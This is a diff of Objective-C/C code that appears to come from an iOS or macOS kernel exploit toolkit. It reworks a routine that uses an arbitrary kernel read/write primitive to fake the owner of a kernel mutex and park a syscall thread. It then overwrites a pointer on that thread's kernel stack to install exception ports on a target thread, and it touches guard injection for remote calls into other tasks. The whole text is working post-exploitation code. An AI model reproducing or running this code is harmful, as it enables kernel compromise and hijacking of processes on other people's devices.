@@ -508,6 +508,24 @@ static BOOL KPRClearInMachException(uint64_t thread, int tries) {
     return KPRRead64(addr, &now) && !(now & (uint64_t)kKPRTHInMachException);
 }
 
+static void KPRDumpFnHex(void *fn, NSMutableString *report, const char *label) {
+    uint64_t clean = ((uint64_t)(uintptr_t)fn) & 0x7fffffffffULL;
+    Dl_info info;
+    memset(&info, 0, sizeof(info));
+    int hasInfo = dladdr(fn, &info);
+    [report appendFormat:@"  %s dlsym=%p clean=0x%llx dladdr=%d sym=%s img=%s\n",
+     label, fn, (unsigned long long)clean, hasInfo,
+     (hasInfo && info.dli_sname) ? info.dli_sname : "?",
+     (hasInfo && info.dli_fname) ? info.dli_fname : "?"];
+    if (KPRIsFnVA(clean)) {
+        uint8_t code[32];
+        memcpy(code, (const void *)(uintptr_t)clean, sizeof(code));
+        NSMutableString *hex = [NSMutableString string];
+        for (int i = 0; i < 32; i++) [hex appendFormat:@"%02x", code[i]];
+        [report appendFormat:@"  %s first32=%@\n", label, hex];
+    }
+}
+
 static BOOL KPRInstallActions(uint64_t selfTask, uint64_t targetThread,
                               uint64_t targetTro, uint64_t slide,
                               mach_port_t exPort, BOOL *outUnsafe,
@@ -522,23 +540,29 @@ static BOOL KPRInstallActions(uint64_t selfTask, uint64_t targetThread,
         return NO;
     }
 
+    pthread_t dummyPt = NULL, callPt = NULL;
     mach_port_t dummyPort = MACH_PORT_NULL, callPort = MACH_PORT_NULL, callMon = MACH_PORT_NULL;
     uint64_t dummyThread = 0, dummyTro = 0, callThread = 0, mutexDataAddr = 0;
-    void *callStack = NULL;
     uint64_t origMutexQ = 0;
-    BOOL fakeMutexSet = NO, callResumed = NO, callGotMsg = NO;
+    BOOL fakeMutexSet = NO, callStarted = NO, callParked = NO, replySent = NO, finished = NO;
     BOOL result = NO, unsafeKeepAlive = NO;
 
-    dummyPort = MACH_PORT_NULL;
-    if (thread_create(mach_task_self(), &dummyPort) != KERN_SUCCESS) {
-        [report appendString:@"  install: thread_create dummy failed\n"];
+    void *dummyFn = dlsym(RTLD_DEFAULT, "getpid");
+    void *callFn = dlsym(RTLD_DEFAULT, "thread_set_exception_ports");
+    KPRDumpFnHex(callFn, report, "callFn");
+    if (!dummyFn || !callFn) goto cleanup;
+
+    if (pthread_create_suspended_np(&dummyPt, NULL,
+            (void *(*)(void *))dummyFn, NULL) != 0) {
+        [report appendString:@"  install: pthread_create_suspended dummy failed\n"];
         goto cleanup;
     }
-    usleep(30000);
+    usleep(50000);
+    dummyPort = pthread_mach_thread_np(dummyPt);
     dummyThread = KPRThreadByPort(selfTask, dummyPort);
     dummyTro = dummyThread ? KPRTroForThread(dummyThread) : 0;
-    if (!dummyThread || !dummyTro) {
-        [report appendString:@"  install: dummy thread resolution failed\n"];
+    if (!dummyThread || !dummyTro || !dummyPort) {
+        [report appendString:@"  install: dummy thread/tro/port resolution failed\n"];
         goto cleanup;
     }
 
@@ -567,12 +591,14 @@ static BOOL KPRInstallActions(uint64_t selfTask, uint64_t targetThread,
         goto cleanup;
     }
 
-    if (thread_create(mach_task_self(), &callPort) != KERN_SUCCESS) {
-        [report appendString:@"  install: thread_create call failed\n"];
+    if (pthread_create_suspended_np(&callPt, NULL,
+            (void *(*)(void *))(uintptr_t)0x1, NULL) != 0) {
+        [report appendString:@"  install: pthread_create_suspended call failed\n"];
         goto cleanup;
     }
-    usleep(30000);
-    callThread = KPRThreadByPort(selfTask, callPort);
+    usleep(50000);
+    callPort = pthread_mach_thread_np(callPt);
+    callThread = callPort ? KPRThreadByPort(selfTask, callPort) : 0;
     if (!callThread || !KPRTroForThread(callThread)) {
         [report appendString:@"  install: call thread resolution failed\n"];
         goto cleanup;
@@ -580,20 +606,14 @@ static BOOL KPRInstallActions(uint64_t selfTask, uint64_t targetThread,
     callMon = KPRCreateExceptionPort();
     if (!callMon) goto cleanup;
     kern_return_t kr = thread_set_exception_ports(callPort,
-        EXC_MASK_BAD_ACCESS | EXC_MASK_BAD_INSTRUCTION, callMon,
-        kKPRExcBehavior, ARM_THREAD_STATE64);
+        EXC_MASK_BAD_ACCESS | EXC_MASK_BAD_INSTRUCTION | EXC_MASK_BREAKPOINT,
+        callMon, kKPRExcBehavior, ARM_THREAD_STATE64);
     if (kr != KERN_SUCCESS) {
         [report appendFormat:@"  install: callMon set_exception_ports kr=0x%x\n", kr];
         goto cleanup;
     }
 
-    callStack = malloc(0x10000);
-    if (!callStack) goto cleanup;
-    memset(callStack, 0, 0x10000);
-
-    void *callFn = dlsym(RTLD_DEFAULT, "thread_set_exception_ports");
-    if (!callFn) goto cleanup;
-
+    // Arm fake owner on dummy's lck_mtx so the syscall thread blocks in lck_mtx_lock.
     if (!KPRWriteAllowed(mutexDataAddr, 8) ||
         krw_kmax64(mutexDataAddr, ownerCtid) != KRWStatusOK) {
         [report appendString:@"  install: fake owner max write failed\n"];
@@ -613,63 +633,62 @@ static BOOL KPRInstallActions(uint64_t selfTask, uint64_t targetThread,
         goto cleanup;
     }
 
-    KPRThreadState64 st;
-    memset(&st, 0, sizeof(st));
-    mach_msg_type_number_t stateCount = ARM_THREAD_STATE64_COUNT;
-    kr = thread_get_state(callPort, ARM_THREAD_STATE64, (thread_state_t)&st, &stateCount);
-    if (kr != KERN_SUCCESS || stateCount != ARM_THREAD_STATE64_COUNT) {
-        [report appendFormat:@"  install: call thread_get_state kr=0x%x count=%u\n", kr, stateCount];
-        goto cleanup;
-    }
-    memset(st.__x, 0, sizeof(st.__x));
-    st.__fp = 0;
-    st.__sp = (uint64_t)(uintptr_t)callStack + 0x8000;
-    st.__x[0] = dummyPort;
-    st.__x[1] = kKPRInstallMask;
-    st.__x[2] = exPort;
-    st.__x[3] = kKPRExcBehavior;
-    st.__x[4] = ARM_THREAD_STATE64;
-    arm_thread_state64_t s64;
-    memcpy(&s64, &st, sizeof(st));
-    arm_thread_state64_set_pc_fptr(s64, callFn);
-    void (*doneTrap)(void) = KPRCallDoneTrap;
-    arm_thread_state64_set_lr_fptr(s64, doneTrap);
-    memcpy(&st, &s64, sizeof(st));
-    [report appendFormat:@"  install: bootstrap flags=0x%x cpsr=0x%x pc=0x%llx lr=0x%llx sp=0x%llx\n",
-     st.__flags, st.__cpsr, (unsigned long long)st.__pc,
-     (unsigned long long)st.__lr, (unsigned long long)st.__sp];
-    kr = thread_set_state(callPort, ARM_THREAD_STATE64, (thread_state_t)&st,
-                          ARM_THREAD_STATE64_COUNT);
-    if (kr != KERN_SUCCESS) {
-        [report appendFormat:@"  install: call thread_set_state kr=0x%x\n", kr];
-        goto cleanup;
-    }
+    // Bootstrap call thread via its exception on starting PC=0x1 (legacy path).
     kr = thread_resume(callPort);
     if (kr != KERN_SUCCESS) {
         [report appendFormat:@"  install: call thread_resume kr=0x%x\n", kr];
         goto cleanup;
     }
-    callResumed = YES;
+    callStarted = YES;
 
-    usleep(150000);
-    KPRExcMsg early;
-    if (KPRWaitException(callMon, &early, 0)) {
-        callGotMsg = YES;
-        [report appendFormat:@"  install: syscall thread returned early without blocking exc=%u code1=0x%llx code2=0x%llx pc=0x%llx lr=0x%llx sp=0x%llx x0=0x%llx flags=0x%x\n",
-         early.exception, (unsigned long long)early.codeFirst,
-         (unsigned long long)early.codeSecond,
-         (unsigned long long)early.threadState.__pc,
-         (unsigned long long)early.threadState.__lr,
-         (unsigned long long)early.threadState.__sp,
-         (unsigned long long)early.threadState.__x[0], early.threadState.__flags];
+    KPRExcMsg bootExc;
+    if (!KPRWaitException(callMon, &bootExc, 5000)) {
+        [report appendString:@"  install: bootstrap fault timeout on callMon\n"];
         goto cleanup;
     }
+    callParked = YES;
+    [report appendFormat:@"  install: bootExc exc=%u code1=0x%llx code2=0x%llx pc=0x%llx sp=0x%llx flags=0x%x\n",
+     bootExc.exception, (unsigned long long)bootExc.codeFirst,
+     (unsigned long long)bootExc.codeSecond,
+     (unsigned long long)bootExc.threadState.__pc,
+     (unsigned long long)bootExc.threadState.__sp, bootExc.threadState.__flags];
 
+    KPRThreadState64 st = bootExc.threadState;
+    st.__x[0] = dummyPort;
+    st.__x[1] = kKPRInstallMask;
+    st.__x[2] = exPort;
+    st.__x[3] = kKPRExcBehavior;
+    st.__x[4] = ARM_THREAD_STATE64;
+    st.__pc = (uint64_t)(uintptr_t)callFn;
+    st.__lr = kKPRFakeLR;
+    st.__flags = 0;
+
+    if (!KPRSendReply(&bootExc, &st, 0)) {
+        [report appendString:@"  install: bootstrap reply send failed\n"];
+        goto cleanup;
+    }
+    replySent = YES;
+    callParked = NO;
+
+    // Confirm the syscall thread actually parks in lck_mtx_lock (no early return).
     uint64_t slot = 0, kstack = 0;
     BOOL needle = NO;
     uint64_t wantLr = kKPRUnslidLRAftLock + slide;
     for (int it = 0; it < 10 && !needle; it++) {
-        if (it) usleep(150000);
+        usleep(it ? 150000 : 120000);
+        KPRExcMsg early;
+        if (KPRWaitException(callMon, &early, 0)) {
+            callParked = YES;
+            [report appendFormat:@"  install: early fault after bootstrap exc=%u code1=0x%llx code2=0x%llx pc=0x%llx lr=0x%llx sp=0x%llx x0=0x%llx flags=0x%x\n",
+             early.exception, (unsigned long long)early.codeFirst,
+             (unsigned long long)early.codeSecond,
+             (unsigned long long)early.threadState.__pc,
+             (unsigned long long)early.threadState.__lr,
+             (unsigned long long)early.threadState.__sp,
+             (unsigned long long)early.threadState.__x[0], early.threadState.__flags];
+            goto cleanup;
+        }
+
         uint64_t rawKS = 0;
         for (int r = 0; r < 4 && !rawKS; r++) {
             KPRRead64(callThread + kKPRThreadKStackPtrOff, &rawKS);
@@ -678,8 +697,7 @@ static BOOL KPRInstallActions(uint64_t selfTask, uint64_t targetThread,
         kstack = KPStripKernelPtr39(rawKS);
         if (!KPIsKernelPtr39(kstack)) continue;
         uint64_t frameSlot = KPRFindSpilledSlot(kstack, wantLr, report);
-        uint64_t spilledRaw = 0;
-        uint64_t spilled = 0;
+        uint64_t spilledRaw = 0, spilled = 0;
         if (frameSlot && KPRRead64(frameSlot, &spilledRaw)) {
             spilled = KPStripKernelPtr39(spilledRaw);
         }
@@ -700,7 +718,7 @@ static BOOL KPRInstallActions(uint64_t selfTask, uint64_t targetThread,
     }
 
     if (!needle || !slot || !KPRWriteAllowed(slot, 8)) {
-        [report appendString:@"  install: needle not found on kernel stack; releasing cleanly\n"];
+        [report appendString:@"  install: needle not found on kernel stack; will release cleanly\n"];
         goto cleanup;
     }
 
@@ -726,7 +744,7 @@ static BOOL KPRInstallActions(uint64_t selfTask, uint64_t targetThread,
      patched, (unsigned long long)slot, (unsigned long long)slotNow,
      (unsigned long long)targetTro];
 
-    // 0x40000000 (bit 30) enables lck_mtx_unlock turnstile wakeup path on kick.
+    // Release with 0x40000000 (bit 30) so kick's lck_mtx_unlock takes wakeup path.
     BOOL relOK = NO;
     uint64_t relVal = (origMutexQ & 0xffffffff00000000ULL) | kKPRMutexReleaseFlag;
     for (int attempt = 0; attempt < 4 && !relOK; attempt++) {
@@ -745,16 +763,17 @@ static BOOL KPRInstallActions(uint64_t selfTask, uint64_t targetThread,
     [report appendFormat:@"  install: release ok=%d kick kr=0x%x\n", relOK, kick];
 
     KPRExcMsg doneExc;
-    BOOL finished = NO;
     for (int w = 0; w < 20 && !finished; w++) {
         if (KPRWaitException(callMon, &doneExc, 150)) {
-            callGotMsg = YES;
+            callParked = YES;
             uint64_t pcLow = doneExc.threadState.__pc & 0xffffffffULL;
-            [report appendFormat:@"  install: callThread exit msg exc=%u code1=0x%llx code2=0x%llx pc=0x%llx lr=0x%llx\n",
+            [report appendFormat:@"  install: callThread exit msg exc=%u code1=0x%llx code2=0x%llx pc=0x%llx lr=0x%llx sp=0x%llx flags=0x%x\n",
              doneExc.exception, (unsigned long long)doneExc.codeFirst,
              (unsigned long long)doneExc.codeSecond,
              (unsigned long long)doneExc.threadState.__pc,
-             (unsigned long long)doneExc.threadState.__lr];
+             (unsigned long long)doneExc.threadState.__lr,
+             (unsigned long long)doneExc.threadState.__sp,
+             doneExc.threadState.__flags];
             if (doneExc.exception == EXC_BAD_ACCESS &&
                 (doneExc.codeSecond == kKPRFakeLR || pcLow == (uint32_t)kKPRFakeLR)) {
                 finished = YES;
@@ -774,76 +793,67 @@ static BOOL KPRInstallActions(uint64_t selfTask, uint64_t targetThread,
     result = (patched && finished && slotNow == targetTro);
 
 cleanup:
-    if (fakeMutexSet && mutexDataAddr) {
-        if (!callGotMsg) {
-            uint64_t relVal = (origMutexQ & 0xffffffff00000000ULL) | kKPRMutexReleaseFlag;
-            KPRWriteQwordExact(mutexDataAddr, relVal);
+    ;
+    // Resolve fake mutex ownership safely.
+    uint64_t mNowQ = 0;
+    BOOL mQOK = mutexDataAddr ? KPRRead64(mutexDataAddr, &mNowQ) : YES;
+    BOOL mutexOwnerZero = mQOK && ((mNowQ & 0x0fffffffULL) == 0);
+
+    if (fakeMutexSet && !mutexOwnerZero && mutexDataAddr) {
+        if (callParked) {
+            // Thread is parked on our exception port, not sleeping on the mutex.
+            KPRWriteQwordExact(mutexDataAddr, 0);
+        } else {
+            uint64_t relVal2 = (origMutexQ & 0xffffffff00000000ULL) | kKPRMutexReleaseFlag;
+            KPRWriteQwordExact(mutexDataAddr, relVal2);
             if (dummyPort) {
                 thread_set_exception_ports(dummyPort, 0, exPort,
                     kKPRExcBehavior, ARM_THREAD_STATE64);
             }
         }
         fakeMutexSet = NO;
+        if (KPRRead64(mutexDataAddr, &mNowQ)) {
+            mutexOwnerZero = ((mNowQ & 0x0fffffffULL) == 0);
+        }
     }
 
-    if (callPort != MACH_PORT_NULL) {
-        BOOL safeToTerminate = (!callResumed || callGotMsg);
-        if (!result && callResumed && !callGotMsg) {
-            // Give the syscall thread one more chance to exit before terminate.
-            KPRExcMsg late;
-            if (callMon && KPRWaitException(callMon, &late, 1500)) {
-                callGotMsg = YES;
-                safeToTerminate = YES;
-            }
+    if (callStarted && !callParked && !finished && !mutexOwnerZero) {
+        // Give a running/sleeping syscall thread one short window to return.
+        KPRExcMsg late;
+        if (callMon && KPRWaitException(callMon, &late, 1500)) {
+            callParked = YES;
         }
-        if (safeToTerminate) {
+        if (KPRRead64(mutexDataAddr, &mNowQ)) {
+            mutexOwnerZero = ((mNowQ & 0x0fffffffULL) == 0);
+        }
+    }
+
+    BOOL callSafeToTerminate = (!callStarted ||
+        (!replySent && callParked) || finished || (callParked && mutexOwnerZero));
+
+    if (callPort != MACH_PORT_NULL) {
+        if (callSafeToTerminate) {
             thread_terminate(callPort);
-            KPRDeallocPort(callPort);
-            callPort = MACH_PORT_NULL;
-            if (callMon != MACH_PORT_NULL) {
-                mach_port_destruct(mach_task_self(), callMon, 0, 0);
-                callMon = MACH_PORT_NULL;
-            }
-            if (callStack) {
-                free(callStack);
-                callStack = NULL;
-            }
+            KPRStartPortServerOnce(callMon, NO, NULL, 0);
         } else {
-            // Never terminate a thread that may still hold an lck_mtx; leave
-            // all backing objects and user port rights alive in this task.
             unsafeKeepAlive = YES;
             result = NO;
             if (outUnsafe) *outUnsafe = YES;
             gKPRUnsafeInstall = YES;
-            if (callMon) {
-                KPRStartPortServerOnce(callMon, NO, NULL, 0);
-                callMon = MACH_PORT_NULL; // server owns it now
-            }
-            // Intentionally leak callPort, dummyPort, callStack while parked.
-            callPort = MACH_PORT_NULL;
-            dummyPort = MACH_PORT_NULL;
-            if (callStack) callStack = NULL;
+            [report appendString:@"  install: WARN callThread retained alive (no terminate; server on callMon)\n"];
+            KPRStartPortServerOnce(callMon, NO, NULL, 0);
         }
     }
 
-    if (dummyPort != MACH_PORT_NULL) {
-        if (!unsafeKeepAlive && dummyThread) {
-            uint64_t mNow = 0;
-            if (!KPRRead64(dummyThread + kKPRThreadMutexDataOff, &mNow) ||
-                (mNow & 0xffffffffULL & 0x0fffffffULL) == 0) {
-                thread_terminate(dummyPort);
-            }
+    if (dummyPort != MACH_PORT_NULL && !unsafeKeepAlive && dummyThread) {
+        uint64_t dm = 0;
+        if (!KPRRead64(dummyThread + kKPRThreadMutexDataOff, &dm) ||
+            (dm & 0x0fffffffULL) == 0) {
+            thread_terminate(dummyPort);
         }
-        KPRDeallocPort(dummyPort);
-        dummyPort = MACH_PORT_NULL;
     }
-    if (callStack) free(callStack);
     return result;
 }
-
-// ---------------------------------------------------------------------------
-// Guard injection + remote-call session
-// ---------------------------------------------------------------------------
 
 static BOOL KPRInjectGuard(KPRSession *s, NSMutableString *report) {
     uint64_t guardAddr = s->task + kKPRTaskExcGuardOff;
